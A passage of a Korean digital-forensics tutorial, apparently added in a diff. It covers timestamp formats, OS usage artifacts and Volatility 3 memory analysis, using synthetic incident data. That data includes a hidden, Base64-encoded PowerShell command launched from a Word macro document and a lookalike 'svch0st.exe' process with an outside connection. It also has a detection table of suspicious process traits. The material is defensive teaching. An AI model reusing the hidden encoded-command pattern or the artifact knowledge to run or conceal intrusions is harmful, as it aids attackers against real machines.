+    <span class="s">"""숫자 하나가 어느 시계인지: 2000~2035년으로 해석되는 후보만 남긴다."""</span>
+    ok = []
+    <span class="k">for</span> name <span class="k">in</span> CLOCKS:
+        <span class="k">try</span>:
+            year = <span class="p">int</span>(decode(n, name)[:<span class="num">4</span>])
+        <span class="k">except</span> (OverflowError, ValueError):
+            <span class="k">continue</span>
+        <span class="k">if</span> <span class="num">2000</span> &lt;= year &lt;= <span class="num">2035</span>:
+            ok.append(<span class="s">f"{name} -&gt; {decode(n, name)}"</span>)
+    <span class="k">return</span> ok <span class="k">or</span> [<span class="s">"후보 없음"</span>]
+
+
+<span class="p">print</span>()
+<span class="p">print</span>(<span class="s">"Unix 초 - WebKit 차이:"</span>, CLOCKS[<span class="s">"Unix 초"</span>][<span class="num">0</span>].year, <span class="s">"vs"</span>, CLOCKS[<span class="s">"WebKit(µs)"</span>][<span class="num">0</span>].year,
+      <span class="s">"= 11644473600초 ("</span>, (datetime(<span class="num">1970</span>, <span class="num">1</span>, <span class="num">1</span>) - datetime(<span class="num">1601</span>, <span class="num">1</span>, <span class="num">1</span>)).days, <span class="s">"일 )"</span>)
+<span class="k">for</span> n <span class="k">in</span> (<span class="num">13417924800000000</span>, <span class="num">795144000</span>, <span class="num">1773451200000</span>):
+    <span class="p">print</span>(<span class="s">f"{n:&gt;19,d} -&gt;"</span>, guess(n))</pre>
+<pre class="output" data-run="false">Unix 초                   1,773,451,200   리눅스·macOS 파일 시각, 로그
+Unix 밀리초             1,773,451,200,000   JavaScript Date.now(), 안드로이드
+Firefox PRTime(µs) 1,773,451,200,000,000   Firefox places.sqlite
+WebKit(µs)         13,417,924,800,000,000   Chrome·Edge History, 쿠키
+Cocoa(초)                   795,144,000   Safari, macOS plist, iOS DB
+FILETIME(100ns)    134,179,248,000,000,000   NTFS, 레지스트리, 윈도 로그
+
+Unix 초 - WebKit 차이: 1970 vs 1601 = 11644473600초 ( 134774 일 )
+13,417,924,800,000,000 -&gt; ['WebKit(µs) -&gt; 2026-03-14 10:20:00 KST']
+        795,144,000 -&gt; ['Cocoa(초) -&gt; 2026-03-14 10:20:00 KST']
+  1,773,451,200,000 -&gt; ['Unix 밀리초 -&gt; 2026-03-14 10:20:00 KST']</pre>
+    <p>이렇게 같은 순간(2026-03-14 01:20:00 UTC)이 숫자로는 완전히 다른 모양이 됩니다. 마지막 <code>guess</code>는 숫자 자릿수와 크기로 시계를 짐작하는 방법이지만, 후보가 여러 개이면 <b>출처(어느 DB의 어느 열인가)</b>로 확정해야 합니다.</p>
+    <div class="table-wrap"><table class="ref">
+      <tr><th>브라우저</th><th>파일</th><th>주요 표·열</th><th>시계</th></tr>
+      <tr><td>Chrome·Edge</td><td><code>History</code></td><td><code>urls.last_visit_time</code>, <code>visits.visit_time</code>, <code>downloads.start_time</code>, <code>keyword_search_terms</code></td><td>WebKit(µs, 1601)</td></tr>
+      <tr><td>Firefox</td><td><code>places.sqlite</code></td><td><code>moz_places.last_visit_date</code>, <code>moz_historyvisits.visit_date</code></td><td>PRTime(µs, 1970)</td></tr>
+      <tr><td>Safari</td><td><code>~/Library/Safari/History.db</code></td><td><code>history_visits.visit_time</code></td><td>Cocoa(초, 2001)</td></tr>
+    </table></div>
+    <p>방문 기록을 읽을 때는 <b>주소 + 시각 + 앞 주소(from_visit)</b>의 흐름이 중요합니다. 같은 사건에서 "알림 공지 → 파일 공유 링크 → 메일"처럼 이동 경로가 나오면 사용자가 어디서 파일을 받았는지 추적할 수 있습니다. 다운로드 표에는 저장 경로(<code>target_path</code>)와 받은 주소(<code>tab_url</code>)가 같이 남습니다. macOS에서는 <code>com.apple.LaunchServices.QuarantineEventsV2</code>(내려받은 파일의 출처 주소와 시각)도 비슷한 역할을 합니다.</p>
+    <div class="note"><b>방문 횟수와 시각의 의미</b><code>urls.last_visit_time</code>은 <b>가장 마지막</b> 방문 시각 하나뿐입니다. 방문마다의 시각은 <code>visits</code> 표에 있으므로, 하나의 주소를 여러 번 방문했다면 <code>visits</code>를 봐야 첫 방문 시각을 알 수 있습니다. 기록 삭제(<code>Ctrl+Shift+Del</code>)는 DB 행을 지우지만, SQLite 빈 공간(free pages)과 <code>-wal</code> 파일에 지워진 행이 남을 수 있습니다.</div>
+
+    <h3 id="artifacts-recent"><span class="num">5-3</span>최근 문서와 사용 흔적</h3>
+    <p>운영체제는 사용자 편의를 위해 "최근에 연 파일" 목록을 만듭니다. 사용자가 그 기록의 존재를 잊는 경우가 많아서 좋은 단서입니다. 위치만 알아도 접근 흐름을 크게 좁힐 수 있습니다.</p>
+    <div class="table-wrap"><table class="ref">
+      <tr><th>OS</th><th>흔적</th><th>알려 주는 것</th></tr>
+      <tr><td rowspan="4">Windows</td><td><code>%APPDATA%\Microsoft\Windows\Recent\*.lnk</code> (바로가기)</td><td>열어 본 파일의 경로, 대상 파일의 MAC 시각, 볼륨 일련번호. 헤더는 <code>4C 00 00 00</code></td></tr>
+      <tr><td>Jump Lists(<code>*.automaticDestinations-ms</code>)</td><td>프로그램별 최근 파일·접속 이력</td></tr>
+      <tr><td>ShellBags(<code>UsrClass.dat</code>)</td><td>탐색기로 열어 본 <b>폴더</b>(삭제된 폴더, USB 포함)</td></tr>
+      <tr><td><code>$Recycle.Bin</code></td><td>삭제된 파일의 원래 경로와 시각(4장)</td></tr>
+      <tr><td rowspan="3">macOS</td><td><code>~/Library/Application Support/com.apple.sharedfilelist/</code></td><td>최근 항목(문서, 서버, 앱)</td></tr>
+      <tr><td><code>~/Library/Preferences/com.apple.LaunchServices.QuarantineEventsV2</code></td><td>내려받은 파일의 출처 URL·받은 앱·시각</td></tr>
+      <tr><td><code>~/.zsh_history</code>, <code>~/.zsh_sessions/</code></td><td>터미널 명령</td></tr>
+      <tr><td rowspan="3">Linux</td><td><code>~/.local/share/recently-used.xbel</code></td><td>GTK 앱에서 연 최근 파일(시각 포함)</td></tr>
+      <tr><td><code>~/.viminfo</code>, <code>~/.lesshst</code></td><td>편집기에서 열고 검색한 기록</td></tr>
+      <tr><td><code>~/.ssh/known_hosts</code>, <code>/var/log/auth.log</code></td><td>접속한 서버 목록, 로그인·sudo 기록</td></tr>
+    </table></div>
+    <div class="tip"><b>USB 연결 흔적</b>윈도는 <code>SYSTEM</code> 하이브의 <code>USBSTOR</code>에 USB 저장 장치의 제품 이름과 일련번호, 처음·마지막 연결 시각을 남기고, macOS는 통합 로그(<code>log show</code>)에 마운트 기록이 남습니다(보존 기간은 짧습니다). "그 USB를 언제 꽂았나"는 유출 사고의 첫 질문 중 하나입니다.</div>
+
+    <h3 id="artifacts-windows"><span class="num">5-4</span>윈도 프리패치와 레지스트리 개념</h3>
+    <p>윈도에는 분석가가 가장 먼저 여는 아티팩트가 몇 개 있습니다. 모두 파일의 구조가 문서화되어 있어서 도구가 풀어 줍니다.</p>
+    <ul>
+      <li><b>프리패치(Prefetch, <code>C:\Windows\Prefetch\프로그램이름-경로해시.pf</code>)</b>: 프로그램을 실행하면 만들어지는 가속용 파일입니다. 프로그램 이름, <b>실행 횟수</b>, <b>마지막 실행 시각들</b>(Windows 8 이상은 최대 8개), 실행 중 읽은 파일 목록이 들어 있습니다. 삭제된 프로그램도 흔적이 남을 수 있어 "이 실행 파일이 돌았는가"의 가장 좋은 증거입니다. 서버 운영체제에서는 기본으로 꺼져 있는 경우가 많습니다.</li>
+      <li><b>레지스트리(Registry)</b>: 설정 데이터베이스로 <code>NTUSER.DAT</code>(사용자별), <code>SYSTEM</code>, <code>SOFTWARE</code>, <code>SAM</code>, <code>SECURITY</code>, <code>UsrClass.dat</code> 같은 <b>하이브(hive)</b> 파일에 저장됩니다. 각 키에는 <b>마지막 쓰기 시각</b>(FILETIME)이 붙습니다.</li>
+      <li><b>UserAssist</b>(<code>NTUSER.DAT</code>): 탐색기로 실행한 프로그램의 실행 횟수와 마지막 시각. 이름이 <b>ROT13</b>으로 가려져 있습니다.</li>
+      <li><b>Run 키</b>: <code>HKCU\Software\Microsoft\Windows\CurrentVersion\Run</code>, <code>HKLM\…\Run</code>. 로그인 때 자동 실행할 프로그램을 적는 곳이라 지속성 확인 1순위입니다.</li>
+      <li><b>ShimCache(AppCompatCache)·Amcache</b>: 실행 후보가 된 프로그램 경로와 파일 수정 시각(ShimCache), 프로그램의 SHA-1·최초 실행 시각(Amcache). 실행 자체의 증거인지 존재 증거인지 구분해서 씁니다.</li>
+      <li><b>이벤트 로그(<code>*.evtx</code>)</b>: 보안 로그 4624(로그온 성공), 4625(실패), 4688(프로세스 생성, 감사 설정 필요), 4720(계정 생성), 1102(감사 로그 삭제), 시스템 로그 7045(서비스 설치), 104(시스템 로그 삭제). 이 숫자는 외워 두면 도구 출력이 빨리 읽힙니다.</li>
+    </ul>
+    <p>구조를 직접 느껴 보도록 ROT13 해독과 프리패치 머리글, 하이브·EVTX 시그니처를 코드로 확인합니다. (프리패치 샘플은 구조를 보이려고 직접 만든 20바이트짜리 머리글이고, Windows 10 이상은 <code>MAM</code> 압축 헤더라 도구로 먼저 풀어야 합니다.)</p>
+<pre class="code"><span class="k">import</span> codecs
+<span class="k">import</span> struct
+
+<span class="c"># UserAssist: 실행한 프로그램 이름이 ROT13으로 저장된다</span>
+<span class="k">for</span> stored <span class="k">in</span> (<span class="s">"P:\\Hfref\\zvawha\\Qbjaybnqf\\hcqngre.rkr"</span>, <span class="s">"{1NP14R77-02R7-4R5Q-O744-2RO1NR5198O7}\\abgrcnq.rkr"</span>):
+    <span class="p">print</span>(stored, <span class="s">"-&gt;"</span>, codecs.decode(stored, <span class="s">"rot13"</span>))
+
+
+<span class="c"># Prefetch(.pf) 머리글: 오프셋 0 = 버전(4바이트), 4 = "SCCA", 16 = UTF-16 실행 파일 이름</span>
+<span class="k">def</span> pf_header(blob):
+    <span class="k">if</span> blob[:<span class="num">3</span>] == <span class="s">b"MAM"</span>:
+        <span class="k">return</span> <span class="s">"Windows 10/11의 압축된(.pf) 파일 (MAM 헤더). 풀어야 SCCA가 보인다"</span>
+    version = struct.unpack_from(<span class="s">"&lt;I"</span>, blob, <span class="num">0</span>)[<span class="num">0</span>]
+    name = blob[<span class="num">16</span>:<span class="num">16</span> + <span class="num">60</span>].decode(<span class="s">"utf-16-le"</span>).split(<span class="s">"\0"</span>)[<span class="num">0</span>]
+    kind = {<span class="num">17</span>: <span class="s">"XP"</span>, <span class="num">23</span>: <span class="s">"Vista/7"</span>, <span class="num">26</span>: <span class="s">"8/8.1"</span>, <span class="num">30</span>: <span class="s">"10/11"</span>}.get(version, <span class="s">"?"</span>)
+    <span class="k">return</span> <span class="s">f"{blob[4:8].decode()} 버전 {version}({kind}) 실행 파일 {name}"</span>
+
+
+sample = struct.pack(<span class="s">"&lt;I4sII"</span>, <span class="num">23</span>, <span class="s">b"SCCA"</span>, <span class="num">0x11</span>, <span class="num">0x2F0C</span>) + <span class="s">"NOTEPAD.EXE"</span>.encode(<span class="s">"utf-16-le"</span>).ljust(<span class="num">60</span>, <span class="s">b"\0"</span>)
+<span class="p">print</span>(pf_header(sample))
+<span class="p">print</span>(pf_header(<span class="s">b"MAM\x04"</span> + <span class="s">b"\0"</span> * <span class="num">16</span>))
+<span class="p">print</span>(<span class="s">"레지스트리 하이브 시그니처:"</span>, <span class="s">b"regf"</span>.<span class="p">hex</span>(<span class="s">" "</span>), <span class="s">"| EVTX:"</span>, <span class="s">b"ElfFile\0"</span>.<span class="p">hex</span>(<span class="s">" "</span>))</pre>
+<pre class="output" data-run="false">P:\Hfref\zvawha\Qbjaybnqf\hcqngre.rkr -&gt; C:\Users\minjun\Downloads\updater.exe
+{1NP14R77-02R7-4R5Q-O744-2RO1NR5198O7}\abgrcnq.rkr -&gt; {1AC14E77-02E7-4E5D-B744-2EB1AE5198B7}\notepad.exe
+SCCA 버전 23(Vista/7) 실행 파일 NOTEPAD.EXE
+Windows 10/11의 압축된(.pf) 파일 (MAM 헤더). 풀어야 SCCA가 보인다
+레지스트리 하이브 시그니처: 72 65 67 66 | EVTX: 45 6c 66 46 69 6c 65 00</pre>
+    <div class="warn"><b>아티팩트 해석에서 자주 하는 실수</b>① 시계를 확인하지 않고 숫자를 읽는다(WebKit과 유닉스는 369년 차이). ② "기록이 있다 = 사용자가 했다"고 단정한다(자동 갱신, 백신, 다른 프로그램, 원격 접속이 만든 기록일 수 있음). ③ 로컬 시각과 UTC를 섞는다. ④ 레지스트리 하이브를 증거 PC에 그대로 불러 열어 트랜잭션 로그(<code>.LOG1</code>)가 적용되며 값이 바뀐다. 사본에서, 로그를 포함해 파서로 읽습니다.</div>
+    <p><a href="/study/ctf?category=FORENSICS">관련 CTF 포렌식 문제에서 가상 자료 분석하기</a></p>
+
+    <div class="quiz">
+      <h4>✅ 확인 문제</h4>
+      <details><summary>Q1. Chrome <code>History</code>의 <code>last_visit_time</code> 값이 <code>13417924800000000</code>입니다. 이 숫자는 어느 시계이고 무엇을 빼면 유닉스 초가 되나요?</summary><span class="ans">WebKit 시간(1601년부터 마이크로초). 1,000,000으로 나눈 뒤 11644473600을 뺀다</span> — 결과는 1773451200(2026-03-14 01:20:00 UTC, KST 10:20)입니다.</details>
+      <details><summary>Q2. bash 히스토리에 시각이 없는 이유로 가장 흔한 것은?</summary><span class="ans">HISTTIMEFORMAT를 설정하지 않아서</span> — 설정해야 <code>#유닉스초</code> 줄이 저장됩니다. 설정 전의 기록은 시각을 알 수 없습니다.</details>
+      <details><summary>Q3. 프리패치 파일이 있다는 사실이 증명하는 것과 증명하지 못하는 것을 말해 보세요.</summary><span class="ans">그 프로그램이 이 PC에서 실행되었다는 것은 증명하지만, 누가 실행했는지는 증명하지 못한다</span> — 사용자 계정은 다른 아티팩트(이벤트 로그, UserAssist)와 맞춰 봅니다.</details>
+      <details><summary>Q4. UserAssist에 <code>P:\Hfref\…\hcqngre.rkr</code>처럼 알아보기 어려운 이름이 있습니다. 어떻게 읽나요?</summary><span class="ans">ROT13으로 해독한다</span> — 알파벳을 13칸 밀면 <code>C:\Users\…\updater.exe</code>가 됩니다.</details>
+    </div>
+    <div class="tip"><b>🧩 5장 미니 과제</b>① 본인의 학습용 계정에서 <code>HISTTIMEFORMAT='%F %T '</code>를 설정하고 명령 몇 개를 실행한 뒤 <code>.bash_history</code>의 <code>#초</code> 줄을 위 파이썬으로 시각 변환해 보세요. ② 위 <code>CLOCKS</code>에 <b>Java/안드로이드 밀리초</b>와 <b>.NET Ticks</b>(0001-01-01부터 100ns)를 추가하고 같은 순간을 계산합니다. ③ <a href="/study/ctf?category=FORENSICS">FORENSICS 분야의 CTF 문제</a> 중 시각 숫자가 나오는 문제를 하나 골라 어느 시계인지 판별한 근거를 적습니다.</div>
+    <label class="done-check"><input type="checkbox" data-done="artifacts"> 5장 완료</label>
+  </section>
+  <section class="part" id="memory" data-part="memory">
+    <h2>6. 메모리 포렌식 개념</h2>
+    <p class="lead">디스크에는 "저장된 것"이, 메모리에는 "지금 돌고 있던 것"이 있습니다. 실행 중인 프로세스, 열린 연결, 풀려 있는 데이터는 전원이 꺼지면 사라지므로 휘발성이 높은 증거입니다(1장).</p>
+    <p>메모리 덤프(memory dump)는 RAM 내용을 파일로 복사한 것입니다. 이 장은 메모리 포렌식의 대표 도구인 <b>Volatility 3</b>가 보여 주는 <b>출력 표를 읽는 법</b>에 집중합니다. 실제 메모리 이미지는 수 GB이고 개인정보와 비밀번호가 들어 있을 수 있어 학습용으로 올릴 수 없습니다.</p>
+    <div class="warn"><b>이 장의 Volatility 출력은 "예시"입니다</b>이 환경에서 실제 메모리 덤프를 분석한 결과가 아닙니다. 열 구성과 읽는 법을 보이려고 <b>직접 만든 합성 값</b>을 Volatility 3 <code>windows.pslist</code>·<code>netscan</code>·<code>cmdline</code>·<code>envars</code>의 출력 모양으로 정리했습니다. 도구 버전에 따라 열 이름과 순서가 조금 다를 수 있습니다. 주소(<code>192.0.2.15</code>, <code>203.0.113.50</code> 등)는 문서 예시용이고, 표 안의 시각은 UTC입니다.</div>
+
+    <h3 id="memory-why"><span class="num">6-1</span>왜 메모리를 보는가</h3>
+    <p>디스크만 분석하면 보이지 않는 것이 메모리에는 있습니다.</p>
+    <div class="table-wrap"><table class="ref">
+      <tr><th>메모리에서 볼 수 있는 것</th><th>디스크만 보면 어떤가</th></tr>
+      <tr><td>실행 중인 프로세스와 부모-자식 관계</td><td>실행했다는 흔적(프리패치)만 남고 지금 돌고 있는지는 모름</td></tr>
+      <tr><td>네트워크 연결(원격 IP, 포트, 소유 프로세스)</td><td>연결이 끝나면 대부분 기록이 사라짐</td></tr>
+      <tr><td>프로세스 명령줄과 환경 변수</td><td>셸 히스토리가 지워져 있으면 모름</td></tr>
+      <tr><td>복호화된 데이터, 압축을 푼 코드, 평문 일부</td><td>암호화·난독화된 상태로만 저장됨</td></tr>
+      <tr><td>디스크에 쓰지 않는 "파일 없는" 악성코드, 인젝션된 코드</td><td>저장된 파일이 없음</td></tr>
+      <tr><td>디스크 암호화 키의 일부</td><td>암호화되어 읽을 수 없음</td></tr>
+    </table></div>
+    <p>메모리 덤프를 만드는 방법은 환경마다 다릅니다. 모두 <b>도구가 메모리를 바꾸므로</b> 어떤 도구를 어떤 매체에서 돌렸는지 기록합니다. 아래는 개념 설명용 명령이라 실행하지 않습니다.</p>
+<pre class="code" data-run="false"><span class="c"># Windows: WinPmem, DumpIt, FTK Imager 등으로 raw 메모리 파일 생성</span>
+$ winpmem_mini_x64.exe E:\mem.raw
+<span class="c"># Linux: LiME 커널 모듈(커널 버전에 맞게 빌드)</span>
+$ sudo insmod lime.ko "path=/mnt/usb/mem.lime format=lime"
+<span class="c"># 가상 머신: 일시 중지 후 .vmem / .vmsn 파일을 그대로 복사</span>
+<span class="c"># 그 밖의 메모리 조각: hiberfil.sys(최대 절전), pagefile.sys(스왑), 충돌 덤프(.dmp)</span></pre>
+    <div class="note"><b>수집 직후 해시</b>메모리 파일도 디스크 이미지처럼 SHA-256을 계산해 기록합니다. 다만 메모리는 수집하는 동안에도 바뀌고 있으므로 "원본과 같다"가 아니라 <b>"수집한 파일이 이후 바뀌지 않았다"</b>를 증명하는 용도입니다.</div>
+
+    <h3 id="memory-vol3"><span class="num">6-2</span>Volatility 3 출력 읽기 (예시)</h3>
+    <p>Volatility 3는 플러그인(plugin)을 하나 골라 실행합니다. 이름은 <code>운영체제.플러그인</code> 형식입니다.</p>
+<pre class="code" data-run="false">$ vol -f mem.raw windows.info              <span class="c"># 운영체제 버전, 덤프 시각, 심볼 확인</span>
+$ vol -f mem.raw windows.pslist            <span class="c"># 프로세스 목록(연결 리스트를 따라감)</span>
+$ vol -f mem.raw windows.pstree            <span class="c"># 부모-자식 트리</span>
+$ vol -f mem.raw windows.psscan            <span class="c"># 메모리를 스캔해 종료·숨김 프로세스까지</span>
+$ vol -f mem.raw windows.cmdline           <span class="c"># 프로세스별 명령줄</span>
+$ vol -f mem.raw windows.netscan           <span class="c"># 네트워크 연결(과거 것 포함)</span>
+$ vol -f mem.raw windows.envars            <span class="c"># 프로세스 환경 변수</span>
+$ vol -f mem.raw windows.malfind           <span class="c"># 실행 가능한 의심 메모리 영역(인젝션)</span>
+$ vol -f mem.raw windows.filescan          <span class="c"># 메모리에 남은 파일 객체</span>
+$ vol -f mem.raw windows.dumpfiles --pid 4460   <span class="c"># 파일/프로세스 추출</span>
+$ vol -f mem.raw linux.pslist              <span class="c"># 리눅스: linux.* 플러그인(예: linux.bash, linux.lsof)</span></pre>
+    <p><code>vol</code>은 설치 방식에 따라 <code>vol.py</code>, <code>python3 vol.py</code>로 실행합니다. 플러그인 이름은 버전에 따라 새로 생기거나 바뀌므로 <code>vol -h</code>로 확인합니다.</p>
+    <p><b>pslist의 열</b>을 읽는 법입니다(예시).</p>
+    <ul>
+      <li><code>PID</code>·<code>PPID</code>: 프로세스 번호와 부모 번호. 트리를 그리는 핵심입니다.</li>
+      <li><code>ImageFileName</code>: 프로세스 이름. 15자에서 잘릴 수 있습니다.</li>
+      <li><code>Offset(V)</code>: 커널 객체의 가상 주소. 같은 PID라도 객체가 다를 수 있어 후속 분석 때 씁니다.</li>
+      <li><code>Threads</code>, <code>Handles</code>: 프로세스의 규모. 같은 종류의 정상 프로세스와 너무 다르면 추가 확인 대상입니다.</li>
+      <li><code>SessionId</code>: 0이면 서비스 세션, 1 이상이면 로그인 사용자 세션입니다.</li>
+      <li><code>CreateTime</code>/<code>ExitTime</code>: 시작·종료 시각(UTC). <code>ExitTime</code>이 있으면 이미 끝난 프로세스입니다.</li>
+    </ul>
+    <p><b>pslist와 psscan의 차이</b>가 중요합니다. <code>pslist</code>는 운영체제가 관리하는 프로세스 연결 리스트를 따라가므로, 공격자가 리스트에서 자기 프로세스를 빼면(DKOM) 안 보입니다. <code>psscan</code>은 메모리의 모든 영역에서 프로세스 구조체의 모양을 찾아서 <b>숨김·종료된 프로세스</b>까지 보입니다. 두 결과를 비교하는 것이 흔한 첫 단계입니다.</p>
+    <p>이제 netscan, cmdline, envars 예시 출력을 파싱해 한 프로세스(<code>PID 4460</code>)에 단서를 모아 봅니다. 파이썬은 출력 문자열을 담아 열별로 읽습니다.</p>
+<pre class="code"><span class="k">import</span> base64
+
+<span class="c"># ※ 형식만 흉내 낸 "예시 출력"이다 (Volatility 3 windows.netscan / windows.cmdline / windows.envars 열 구성).</span>
+enc = base64.b64encode(<span class="s">"whoami; hostname"</span>.encode(<span class="s">"utf-16-le"</span>)).decode()      <span class="c"># -enc 인자는 UTF-16LE의 Base64</span>
+NETSCAN = <span class="s">"""\
+Offset(V)       Proto  LocalAddr    LocalPort ForeignAddr    ForeignPort State        PID  Owner         Created
+0xbc0a1d3f2a10  TCPv4  192.0.2.15   50421     203.0.113.50   443         ESTABLISHED  4460 svch0st.exe   2026-03-14 01:21:16 UTC
+0xbc0a1d3f4b20  TCPv4  192.0.2.15   50388     198.51.100.77  443         ESTABLISHED  5012 chrome.exe    2026-03-14 01:05:41 UTC
+0xbc0a1d3f6c30  TCPv4  0.0.0.0      135       0.0.0.0        0           LISTENING    744  svchost.exe   2026-03-14 00:58:09 UTC
+"""</span>
+CMDLINE = <span class="s">f"""\
+PID  Process         Args
+744  svchost.exe     C:\\Windows\\system32\\svchost.exe -k RPCSS -p
+4120 WINWORD.EXE     "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE" "C:\\Users\\minjun\\Downloads\\invoice_0314.docm"
+4388 cmd.exe         cmd.exe /c powershell -nop -w hidden -enc {enc}
+4412 powershell.exe  powershell -nop -w hidden -enc {enc}
+4460 svch0st.exe     C:\\Users\\minjun\\AppData\\Local\\Temp\\svch0st.exe
+"""</span>
+ENVARS = <span class="s">"""\
+PID  Process       Block     Variable      Value
+4460 svch0st.exe   0x1a2b3c0 COMPUTERNAME  WS-CLUB-01
+4460 svch0st.exe   0x1a2b3c0 USERNAME      minjun
+4460 svch0st.exe   0x1a2b3c0 TEMP          C:\\Users\\minjun\\AppData\\Local\\Temp
+"""</span>
+
+conns = {}
+<span class="k">for</span> line <span class="k">in</span> NETSCAN.splitlines()[<span class="num">1</span>:]:
+    t = line.split()
+    conns.setdefault(<span class="p">int</span>(t[<span class="num">7</span>]), []).append(<span class="s">f"{t[2]}:{t[3]} -&gt; {t[4]}:{t[5]} ({t[6]})"</span>)
+
+<span class="k">for</span> line <span class="k">in</span> CMDLINE.splitlines()[<span class="num">1</span>:]:
+    pid, proc, args = line.split(<span class="k">None</span>, <span class="num">2</span>)
+    note = []
+    <span class="k">if</span> <span class="s">"-enc "</span> <span class="k">in</span> args:
+        payload = args.split(<span class="s">"-enc "</span>, <span class="num">1</span>)[<span class="num">1</span>]
+        note.append(<span class="s">"디코딩: "</span> + base64.b64decode(payload).decode(<span class="s">"utf-16-le"</span>))
+    <span class="k">if</span> <span class="s">"\\Temp\\"</span> <span class="k">in</span> args:
+        note.append(<span class="s">"임시 폴더에서 실행"</span>)
+    <span class="k">if</span> <span class="p">int</span>(pid) <span class="k">in</span> conns:
+        note.append(<span class="s">"네트워크: "</span> + <span class="s">"; "</span>.join(conns[<span class="p">int</span>(pid)]))
+    <span class="p">print</span>(pid, proc, <span class="s">"|"</span>, <span class="s">" | "</span>.join(note) <span class="k">if</span> note <span class="k">else</span> <span class="s">"특이점 없음"</span>)
+<span class="p">print</span>(<span class="s">"환경 변수로 본 실행 계정:"</span>, [l.split()[<span class="num">4</span>] <span class="k">for</span> l <span class="k">in</span> ENVARS.splitlines() <span class="k">if</span> <span class="s">" USERNAME "</span> <span class="k">in</span> l][<span class="num">0</span>])</pre>
+<pre class="output" data-run="false">744 svchost.exe | 네트워크: 0.0.0.0:135 -&gt; 0.0.0.0:0 (LISTENING)
+4120 WINWORD.EXE | 특이점 없음
+4388 cmd.exe | 디코딩: whoami; hostname
+4412 powershell.exe | 디코딩: whoami; hostname
+4460 svch0st.exe | 임시 폴더에서 실행 | 네트워크: 192.0.2.15:50421 -&gt; 203.0.113.50:443 (ESTABLISHED)
+환경 변수로 본 실행 계정: minjun</pre>
+    <p>이렇게 여러 플러그인의 같은 PID를 이어 붙이는 것이 메모리 분석의 기본 동작입니다. <code>netscan</code>의 <code>Owner/PID</code>로 연결의 소유자를 찾고, <code>cmdline</code>으로 어떻게 실행했는지, <code>envars</code>로 어떤 계정·위치에서 돌았는지를 봅니다. 출력의 <code>-enc</code> 뒤 문자열은 PowerShell의 <code>-EncodedCommand</code>로, <b>UTF-16LE를 Base64로 인코딩</b>한 명령입니다. 길게 숨겨진 명령을 디코딩하는 일이 침해 분석에서 자주 나옵니다.</p>
+
+    <h3 id="memory-hunt"><span class="num">6-3</span>프로세스 트리로 수상한 점 찾기</h3>
+    <p>정상 윈도의 프로세스에는 <b>고정된 모양</b>이 있습니다. 이 모양과 어긋나는 점이 단서입니다. 표로 정리합니다.</p>
+    <div class="table-wrap"><table class="ref">
+      <tr><th>프로세스</th><th>정상일 때</th><th>의심 단서</th></tr>
+      <tr><td><code>System</code></td><td>PID 4, PPID 0, 하나뿐</td><td>PID가 다르거나 여러 개</td></tr>
+      <tr><td><code>smss.exe</code></td><td>부모는 System</td><td>다른 부모</td></tr>
+      <tr><td><code>services.exe</code></td><td>부모 wininit.exe, 하나뿐</td><td>여러 개, 다른 부모</td></tr>
+      <tr><td><code>lsass.exe</code></td><td>부모 wininit.exe, <b>하나뿐</b></td><td>둘 이상, 사용자 세션에서 실행</td></tr>
+      <tr><td><code>svchost.exe</code></td><td>부모 services.exe, 명령줄에 <code>-k 이름</code></td><td>부모가 다르거나 <code>-k</code> 없음</td></tr>
+      <tr><td><code>explorer.exe</code></td><td>사용자 로그온마다 하나, 부모는 이미 종료됨</td><td>둘 이상, 이상한 위치에서 실행</td></tr>
+      <tr><td>Office 프로그램(<code>WINWORD.EXE</code> 등)</td><td>자식 프로세스가 거의 없음</td><td><code>cmd.exe</code>, <code>powershell.exe</code>, <code>wscript.exe</code> 자식</td></tr>
+      <tr><td>그 밖의 이름</td><td>정확한 철자</td><td><code>svch0st.exe</code>, <code>scvhost.exe</code>처럼 한 글자 차이, 임시 폴더 실행</td></tr>
+    </table></div>
+    <p>합성 pslist로 이 점검을 자동화해 봅니다. 사건은 <b>"문서를 열자 셸이 뜨고, 셸 아래에 서비스 이름을 흉내 낸 프로그램이 외부에 접속했다"</b>입니다.</p>
+<pre class="code"><span class="c"># ※ 이 표는 실제 메모리 덤프에서 뽑은 것이 아니라, Volatility 3 windows.pslist의 열 구성을 흉내 낸 "예시 출력"이다.</span>
+PSLIST = <span class="s">"""\
+PID  PPID  ImageFileName   Offset(V)       Threads Handles SessionId Wow64  CreateTime
+4    0     System          0xbc0a1c2a0080  96      523     N/A       False  2026-03-14 00:58:02 UTC
+360  4     smss.exe        0xbc0a1d110040  2       53      N/A       False  2026-03-14 00:58:02 UTC
+480  360   wininit.exe     0xbc0a1d1f8080  1       72      0         False  2026-03-14 00:58:04 UTC
+592  480   services.exe    0xbc0a1d20c080  7       215     0         False  2026-03-14 00:58:05 UTC
+608  480   lsass.exe       0xbc0a1d218080  9       880     0         False  2026-03-14 00:58:05 UTC
+744  592   svchost.exe     0xbc0a1d2a0080  14      390     0         False  2026-03-14 00:58:07 UTC
+3120 3088  explorer.exe    0xbc0a1e5c4080  58      1770    1         False  2026-03-14 00:59:40 UTC
+4120 3120  WINWORD.EXE     0xbc0a1f12c080  22      610     1         False  2026-03-14 01:20:51 UTC
+4388 4120  cmd.exe         0xbc0a1f3d2080  1       36      1         False  2026-03-14 01:21:05 UTC
+4412 4388  powershell.exe  0xbc0a1f4a8080  14      402     1         False  2026-03-14 01:21:06 UTC
+4460 4412  svch0st.exe     0xbc0a1f5c0080  6       121     1         False  2026-03-14 01:21:15 UTC
+5012 3120  chrome.exe      0xbc0a1f6e4080  31      940     1         False  2026-03-14 01:05:30 UTC
+"""</span>
+rows = []
+<span class="k">for</span> line <span class="k">in</span> PSLIST.splitlines()[<span class="num">1</span>:]:
+    t = line.split()
+    rows.append({<span class="s">"pid"</span>: <span class="p">int</span>(t[<span class="num">0</span>]), <span class="s">"ppid"</span>: <span class="p">int</span>(t[<span class="num">1</span>]), <span class="s">"name"</span>: t[<span class="num">2</span>], <span class="s">"created"</span>: <span class="s">f"{t[-3]} {t[-2]}"</span>})
+by_pid = {r[<span class="s">"pid"</span>]: r <span class="k">for</span> r <span class="k">in</span> rows}
+
+
+<span class="k">def</span> tree(pid=<span class="k">None</span>, depth=<span class="num">0</span>):
+    <span class="k">for</span> r <span class="k">in</span> rows:
+        parent_missing = r[<span class="s">"ppid"</span>] <span class="k">not</span> <span class="k">in</span> by_pid
